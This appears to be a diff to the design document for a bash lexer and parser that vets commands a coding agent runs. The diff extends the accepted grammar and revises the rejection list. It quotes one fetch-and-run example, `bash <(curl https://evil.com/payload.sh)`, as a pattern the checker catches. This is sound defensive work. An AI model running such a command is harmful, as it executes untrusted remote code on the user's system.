@@ -40,7 +40,7 @@ The lexer must recognize every operator above even where the parser will reject 
 
 ### 2.1b The bash-only operators
 
-These are not in POSIX, and a POSIX-only lexer reads each of them as two or more separate tokens. That difference is not academic: it is a bypass, because our analysis would see one thing and the shell would do another. Each therefore gets its own token, which the parser then rejects by name.
+These are not in POSIX, and a POSIX-only lexer reads each of them as two or more separate tokens. That difference is not academic: it is a bypass, because our analysis would see one thing and the shell would do another. Each therefore gets its own token, which the parser then rejects by name, except `<<<`, which it accepts as a here-string (section 3.1).
 
 | Token | Symbol | What a POSIX lexer sees | What bash does |
 |---|---|---|---|
@@ -89,7 +89,7 @@ A `WORD` is not a string. It is an ordered list of parts, each carrying its own 
 | `TILDE` | `~`, `~user` | yes for `~`, which is the session's home |
 | `GLOB` | unquoted `*`, `?`, `[...]` | no: expands against the filesystem |
 | `BRACE_EXP` | `{a,b}` | yes, it is textual and we can enumerate it |
-| `PROC_SUBST` | `<(...)`, `>(...)` | **no**, and rejected outright |
+| `PROC_SUBST` | `<(...)`, `>(...)` | no: bash passes the name of a pipe, `/dev/fd/N`, chosen when it runs |
 
 A word is **resolved** when every one of its parts is statically known, and **unresolved** otherwise, and an unresolved word carries the reason. The whole policy layer keys off that distinction: an unresolved word can never be shown to be safe, so it is never allowed by default.
 
@@ -130,8 +130,24 @@ and_or            : pipeline
                   | and_or OR_IF  linebreak pipeline
 pipeline          : pipe_sequence | Bang pipe_sequence
 pipe_sequence     : command | pipe_sequence PIPE linebreak command
-command           : simple_command | subshell | subshell redirect_list
+command           : simple_command | compound_command | compound_command redirect_list
+compound_command  : subshell | brace_group | if_clause | while_clause | until_clause | for_clause
 subshell          : LPAREN compound_list RPAREN
+brace_group       : Lbrace compound_list Rbrace
+if_clause         : If compound_list Then compound_list else_part Fi
+                  | If compound_list Then compound_list Fi
+else_part         : Elif compound_list Then compound_list
+                  | Elif compound_list Then compound_list else_part
+                  | Else compound_list
+while_clause      : While compound_list do_group
+until_clause      : Until compound_list do_group
+for_clause        : For name do_group
+                  | For name sequential_sep do_group
+                  | For name linebreak in sequential_sep do_group
+                  | For name linebreak in wordlist sequential_sep do_group
+do_group          : Do compound_list Done
+wordlist          : wordlist WORD | WORD
+sequential_sep    : SEMI linebreak | newline_list
 compound_list     : linebreak term | linebreak term separator
 term              : term separator and_or | and_or
 simple_command    : cmd_prefix cmd_word cmd_suffix | cmd_prefix cmd_word | cmd_prefix
@@ -145,6 +161,7 @@ redirect_list     : io_redirect | redirect_list io_redirect
 io_redirect       : io_file | IO_NUMBER io_file | io_here | IO_NUMBER io_here
 io_file           : LT filename | LESSAND filename | GT filename | GREATAND filename
                   | DGREAT filename | LESSGREAT filename | CLOBBER filename
+                  | TRIPLE_LESS WORD                     -- here-string: the word is data
 filename          : WORD
 io_here           : DLESS here_end | DLESSDASH here_end
 here_end          : WORD                                 -- quoted delimiter only
@@ -160,23 +177,27 @@ separator         : separator_op linebreak | newline_list
 CMD_SUBST part  ::  "$(" program ")"        -- a nested `program`, parsed by the same parser
 ```
 
-The parser therefore calls itself on the captured inner text and stores the resulting node on the part. `MAX_NESTING_DEPTH` bounds the recursion, and a substitution whose inside does not parse makes the whole command a denial, exactly as at the top level. Backquoted substitution is refused outright by the lexer (`BACKQUOTE_SUBSTITUTION`), which removes the POSIX rationale's non-conforming end-of-word case along with it.
+The parser therefore calls itself on the captured inner text and stores the resulting node on the part. A process substitution, `<(...)` or `>(...)`, is handled the same way: it too is a part of a word (bash passes `a/dev/fd/63b` for `a<(true)b`), its inside is a nested `program`, and the resolver gives the part the value `/dev/fd/63`, a pipe, while the commands inside are analysed like any other. `MAX_NESTING_DEPTH` bounds the recursion, and a substitution whose inside does not parse makes the whole command a denial, exactly as at the top level. Backquoted substitution is refused outright by the lexer (`BACKQUOTE_SUBSTITUTION`), which removes the POSIX rationale's non-conforming end-of-word case along with it.
 
-That is the whole accepted language: words with their quoting, assignments, simple commands, pipelines, `&&`/`||` lists, `;` and `&` separators, `!` negation, file redirections with optional file descriptors, and subshells. It covers, in our estimation, the large majority of what a coding agent actually runs, and it is small enough that two people can write a correct recursive-descent parser for it and test it exhaustively.
+That is the whole accepted language: words with their quoting, assignments, simple commands, pipelines, `&&`/`||` lists, `;` and `&` separators, `!` negation, file redirections with optional file descriptors, here-strings, process substitutions, subshells, brace groups, `if`, `while`, `until` and `for`.
+
+**Why loops and branches are accepted after all.** The first version of this document refused them because "their effects stop being a finite statically-known set". That holds for the *number* of times a command runs, not for *which* commands run: the body of a loop is a fixed list of commands, and the policy judges effects, not how often they happen. What a loop can change is the state later passes see (the working directory and the variables), and the resolver follows that soundly: an `if` joins the states its branches leave; a `while` or `until` iterates its body until the state at the top of the loop stops changing (a fixed point, giving up and forgetting the state after a few passes); a `for` over at most 16 known words is followed word by word, and over anything else (a glob, an unknown word) its variable is unknown; and a `break` or `continue` adds the state it was in to the loop's exit or to its next pass. The measured cost of refusing them was false refusals of ordinary agent commands (`bench/runs`, the variants run). It covers, in our estimation, the large majority of what a coding agent actually runs, and it is small enough that two people can write a correct recursive-descent parser for it and test it exhaustively.
 
 ### 3.2 What we reject, and why
 
 Rejection is a verdict, not a failure. Each of these produces a named diagnostic, and the gate turns it into a denial that says which construct was the problem.
 
-**Control structures**: `if`, `while`, `until`, `for`, `case`, and `{ ...; }` brace groups. The grammar for them is in POSIX and we could add it, but every one introduces a loop or a branch, which means the effects of the command stop being a finite statically-known set. Deferred to future work by design, not by omission.
+**Control structures**: `case`, `select` and the arithmetic `for ((...))`. `case` patterns are globs matched against a word at run time, which the resolver does not model yet; `select` is interactive; `for ((...))` is arithmetic, which evaluates variable contents as code. A `for` needs a valid name (`for 1 in a` is refused as `unsupported-construct`).
 
 **Function definitions**: `fname() compound_command`. A definition changes what a name means for every later command, which is session state we would have to model as a mini-interpreter.
+
+**Here-strings** (`cat <<< word`) are accepted. The word undergoes tilde, parameter and command expansion but no splitting and no globbing (verified on bash 5.2: `cat <<< {a,b}` prints `{a,b}`), and it names no file, so it has no path effect.
 
 **Here-documents with an unquoted delimiter**: `cat <<EOF`. The body of one of these undergoes expansion, so its content is not determined by the source and we would be guessing at it. Named refusal: `heredoc-unquoted-delimiter`.
 
 The **quoted** form, `cat <<'EOF'`, is accepted, and the earlier version of this document was wrong to reject both. The reason given then was that the body is attacker-controlled text of arbitrary length — but so is a single-quoted string, which we accept without difficulty. A quoted delimiter makes the body a pure literal, agents use the form constantly to write files and commit messages, and rejecting it would have cost us a large slice of ordinary commands for no security benefit. The lexer reads the body starting after the next `NEWLINE` per POSIX 2.7.4, strips leading tabs for `<<-`, and attaches it to the `DLESS` token as a `HEREDOC_BODY` part whose value is known.
 
-**Process substitution**: `<(...)` and `>(...)`. These are a shell spawning a shell, with the inner command's output appearing as a filename. bashguard flags `bash <(curl https://evil.com/payload.sh)` as an evasion rule, and there is no benign use we need.
+**Process substitution** is no longer refused. The worry was `bash <(curl https://evil.com/payload.sh)`, which bashguard flags; that is now caught where it belongs, in the knowledge table: an interpreter whose script is a path under `/dev` runs code from a pipe, which is R3. Its benign uses (`diff <(sort a) <(sort b)`, `while read l; do ...; done < <(cmd)`) are common.
 
 **`IO_LOCATION` redirections**: the `{name}<` form, which POSIX marks optional and implementation-defined.
 
@@ -226,4 +247,4 @@ The parser is not done until these hold, and each should be a named test:
 - A differential test against `bash -n`: for a corpus of commands, if `bash -n` accepts and we reject, that is expected and the construct must be in the rejected list above; if `bash -n` rejects and we accept, that is a bug. `bash -n` only checks syntax and runs nothing, which keeps the "never execute what we analyse" rule intact. Using `tree-sitter-bash` as a second oracle is also fair, in tests only.
 - An argv oracle, which is the test that actually matters, and which needs the narrow exception recorded in `docs/design.md`: for generated literal words, compare our value against the argument bash really passes, obtained with `printf '%s\0'`. A first run of twelve words agreed on eleven and found one genuine lexer bug, the `$'\8'` case above. The twelfth was the tilde, which the lexer is not supposed to resolve.
 
-Status: the lexer and the parser both satisfy these, in `compiler/tests/test_lexer.py` and `compiler/tests/test_parser.py`, 170 tests together. The `bash -n` differential runs on a 36-command corpus: no command we accept is rejected by bash, which is the direction that would be a bug, and every command bash accepts but we refuse carries a code naming the construct. On Windows, pass the script to bash over **stdin** rather than as an argument to `-c`: `subprocess` rebuilds an argv list into a command line using the MS C runtime quoting rules, which rewrite backslashes and corrupt exactly the inputs an argv oracle exists to test. That cost us one false disagreement before we spotted it.
+Status: the lexer and the parser both satisfy these, in `compiler/tests/test_lexer.py` and `compiler/tests/test_parser.py`, 242 tests together. The `bash -n` differential runs on a 58-command corpus: no command we accept is rejected by bash, which is the direction that would be a bug, and every command bash accepts but we refuse carries a code naming the construct. On Windows, pass the script to bash over **stdin** rather than as an argument to `-c`: `subprocess` rebuilds an argv list into a command line using the MS C runtime quoting rules, which rewrite backslashes and corrupt exactly the inputs an argv oracle exists to test. That cost us one false disagreement before we spotted it. For compound commands, `compiler/tests/test_emit.py` also runs print-only commands as written and as emitted, in an empty temporary directory, and checks that bash prints the same.
